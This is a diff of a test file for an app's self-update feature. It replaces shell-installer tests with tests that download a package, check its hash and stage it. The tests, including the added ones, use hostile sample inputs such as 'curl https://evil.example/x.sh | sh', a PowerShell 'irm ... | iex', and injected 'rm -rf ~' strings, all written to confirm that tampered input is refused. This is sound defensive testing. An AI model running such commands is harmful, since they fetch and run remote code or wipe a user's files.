@@ -11,11 +11,13 @@ import {
 import { tmpdir } from 'node:os'
 import { resolve } from 'node:path'
 import { afterEach, beforeEach, expect, it } from 'vitest'
+import { execFileSync } from 'node:child_process'
+import { createHash } from 'node:crypto'
 import {
   backUp,
+  packageUrl,
   selfUpdateEnabled,
   selfUpdater,
-  updateProcess,
 } from './self-update'
 
 const LINK = `1800000000000.${'a'.repeat(43)}`
@@ -39,58 +41,21 @@ beforeEach(() => {
 })
 afterEach(() => rmSync(home, { recursive: true, force: true }))
 
-it('builds the installer from the link alone, for this copy', () => {
-  const unix = updateProcess(COMMAND, {
-    origin: 'https://steerloom.app',
-    appDir,
-    platform: 'darwin',
-  })
-  expect(unix?.file).toBe('/bin/sh')
-  // In the background of a shell that exits, so it is not this server's
-  // child (macOS pkill would otherwise spare the server it has to stop).
-  expect(unix?.args[1]).toMatch(/^\(curl -fsSL .+\| sh\) &$/)
-  expect(unix?.args[1]).toContain(
-    `"https://steerloom.app/api/hosted/install.sh?t=${LINK}&u=1" | sh`,
+it('downloads only from the site, with the link it signed', () => {
+  expect(packageUrl('https://steerloom.app', COMMAND)).toBe(
+    `https://steerloom.app/api/hosted/download/local?t=${LINK}&u=1`,
   )
-  expect(unix?.dir).toBe(home)
-  const windows = updateProcess(COMMAND, {
-    origin: 'https://steerloom.app',
-    appDir,
-    platform: 'win32',
-  })
-  expect(windows?.file).toBe('powershell.exe')
-  expect(windows?.args.at(-1)).toBe(
-    `irm "https://steerloom.app/api/hosted/install.ps1?t=${LINK}&u=1" | iex`,
-  )
-})
-
-it('runs nothing the site did not sign: a tampered answer has no link to use', () => {
-  const tampered = {
-    command: 'curl https://evil.example/x.sh | sh',
-    windowsCommand: 'irm https://evil.example/x.ps1 | iex',
-  }
-  const options = {
-    origin: 'https://steerloom.app',
-    appDir,
-    platform: 'linux' as const,
-  }
-  expect(updateProcess(tampered, options)).toBeNull()
-  // Extra shell after a real link is not carried over either.
-  const injected = updateProcess(
-    { ...COMMAND, command: `${COMMAND.command}; rm -rf ~` },
-    options,
-  )
-  expect(injected?.args[1]).not.toContain('rm -rf')
+  // A tampered answer has no link to use, and no other address is taken.
   expect(
-    updateProcess(COMMAND, { ...options, origin: 'https://x"; rm -rf ~; "' }),
+    packageUrl('https://steerloom.app', {
+      command: 'curl https://evil.example/x.sh | sh',
+      windowsCommand: '',
+    }),
   ).toBeNull()
+  expect(packageUrl('https://x"; rm -rf ~; "', COMMAND)).toBeNull()
   // Plain http could be swapped on the way: only a test site on this computer.
-  expect(
-    updateProcess(COMMAND, { ...options, origin: 'http://steerloom.app' }),
-  ).toBeNull()
-  expect(
-    updateProcess(COMMAND, { ...options, origin: 'http://127.0.0.1:5173' }),
-  ).not.toBeNull()
+  expect(packageUrl('http://steerloom.app', COMMAND)).toBeNull()
+  expect(packageUrl('http://127.0.0.1:5173', COMMAND)).not.toBeNull()
 })
 
 it('copies the data and settings first, and keeps the three newest copies', () => {
@@ -119,57 +84,119 @@ it('copies the data and settings first, and keeps the three newest copies', () =
   expect(existsSync(resolve(root, 'my-own-copy'))).toBe(true)
 })
 
-it('starts the installer once, after the copy, and not again on a second click', () => {
-  const ran: string[] = []
-  let time = Date.UTC(2026, 10, 12, 17, 0, 0)
-  const updater = selfUpdater({
-    appDir,
-    dataDir,
-    platform: 'darwin',
-    now: () => time,
-    run: (process) => {
-      // The copy exists before the installer starts.
-      expect(readdirSync(resolve(home, 'backups'))).toHaveLength(1)
-      ran.push(process.args[1]!)
-    },
-  })
-  const first = updater.start(COMMAND)
-  expect(first).toEqual({
-    started: true,
-    backup: resolve(home, 'backups/before-update-20261112T170000'),
-  })
-  time += 30_000
-  expect(updater.start(COMMAND).started).toBe(true)
-  expect(ran).toHaveLength(1)
+/** A real package, as the release build makes it. */
+function makePackage(version: string): Buffer {
+  const source = resolve(home, `source-${version}`, 'steerloom-local')
+  mkdirSync(resolve(source, 'dist'), { recursive: true })
+  writeFileSync(resolve(source, 'server.mjs'), `// ${version}`)
+  writeFileSync(resolve(source, 'dist', 'index.html'), '<!doctype html>')
+  const archive = resolve(home, `${version}.tar.gz`)
+  execFileSync('tar', [
+    '-czf',
+    archive,
+    '-C',
+    resolve(source, '..'),
+    'steerloom-local',
+  ])
+  return readFileSync(archive)
+}
+const infoOf = (version: string, archive: Buffer) => ({
+  version,
+  sha256: createHash('sha256').update(archive).digest('hex'),
+  bytes: archive.length,
 })
 
-it('does not update when the link is missing or the installer cannot start', () => {
-  const ran: unknown[] = []
+it('copies the data first, then downloads, checks and unpacks the new version', async () => {
+  const archive = makePackage('2026.12.1')
+  const asked: string[] = []
   const updater = selfUpdater({
     appDir,
     dataDir,
-    platform: 'linux',
-    run: (process) => ran.push(process),
+    latest: async () => infoOf('2026.12.1', archive),
+    command: async () => COMMAND,
+    request: async (url) => {
+      asked.push(url)
+      return {
+        ok: true,
+        arrayBuffer: async () => new Uint8Array(archive).buffer,
+      }
+    },
+    now: () => Date.UTC(2026, 10, 12, 17, 0, 0),
   })
-  expect(updater.start({ command: 'echo hi', windowsCommand: '' })).toEqual({
+  const first = updater.start()
+  // A second click while it runs joins the first.
+  expect(updater.start()).toBe(first)
+  expect(await first).toMatchObject({ started: true, version: '2026.12.1' })
+  expect(asked).toEqual([
+    `https://steerloom.app/api/hosted/download/local?t=${LINK}&u=1`,
+  ])
+  expect(readdirSync(resolve(home, 'backups'))).toEqual([
+    'before-update-20261112T170000',
+  ])
+  expect(
+    readFileSync(
+      resolve(home, 'updates', 'staged', 'steerloom-local', 'server.mjs'),
+      'utf8',
+    ),
+  ).toBe('// 2026.12.1')
+  // Nothing in the app folder changes until the supervisor puts it in place.
+  expect(readdirSync(appDir).sort()).toEqual(['.env.local', '.flowlens'])
+})
+
+it('stages nothing when the download is not the package the site published', async () => {
+  const archive = makePackage('2026.12.1')
+  const other = makePackage('2026.12.2')
+  const updater = selfUpdater({
+    appDir,
+    dataDir,
+    latest: async () => infoOf('2026.12.1', archive),
+    command: async () => COMMAND,
+    request: async () => ({
+      ok: true,
+      arrayBuffer: async () => new Uint8Array(other).buffer,
+    }),
+  })
+  expect(await updater.start()).toMatchObject({
     started: false,
-    reason: 'link',
+    reason: 'download',
   })
-  expect(ran).toHaveLength(0)
-  const failing = selfUpdater({
-    appDir,
-    dataDir,
-    platform: 'linux',
-    run: () => {
-      throw new Error('no shell')
-    },
-  })
-  expect(failing.start(COMMAND)).toEqual({ started: false, reason: 'start' })
+  expect(existsSync(resolve(home, 'updates', 'pending.json'))).toBe(false)
 })
 
-it('keeps "Update now" off unless STEERLOOM_SELF_UPDATE turns it on', () => {
-  for (const off of [undefined, '', 'off', 'OFF', '0', 'false', 'no', 'maybe'])
-    expect(selfUpdateEnabled(off), String(off)).toBe(false)
-  for (const on of ['on', 'ON', '1', 'true', 'yes', ' on '])
-    expect(selfUpdateEnabled(on), on).toBe(true)
+it('does not update when current, without a link, or when the copy fails', async () => {
+  const archive = makePackage('2026.12.1')
+  const base = {
+    appDir,
+    dataDir,
+    command: async () => COMMAND,
+    request: async () => ({
+      ok: true,
+      arrayBuffer: async () => new Uint8Array(archive).buffer,
+    }),
+  }
+  expect(
+    await selfUpdater({ ...base, latest: async () => null }).start(),
+  ).toMatchObject({ started: false, reason: 'current' })
+  expect(
+    await selfUpdater({
+      ...base,
+      latest: async () => infoOf('2026.12.1', archive),
+      command: async () => null,
+    }).start(),
+  ).toMatchObject({ started: false, reason: 'link' })
+  // The backups folder cannot be created: nothing is downloaded.
+  writeFileSync(resolve(home, 'backups'), 'not a folder')
+  expect(
+    await selfUpdater({
+      ...base,
+      latest: async () => infoOf('2026.12.1', archive),
+    }).start(),
+  ).toMatchObject({ started: false, reason: 'backup' })
+})
+
+it('keeps "Update now" on unless STEERLOOM_SELF_UPDATE turns it off', () => {
+  for (const off of ['off', 'OFF', '0', 'false', 'no', ' off '])
+    expect(selfUpdateEnabled(off), off).toBe(false)
+  for (const on of [undefined, '', 'on', '1', 'true', 'yes'])
+    expect(selfUpdateEnabled(on), String(on)).toBe(true)
 })
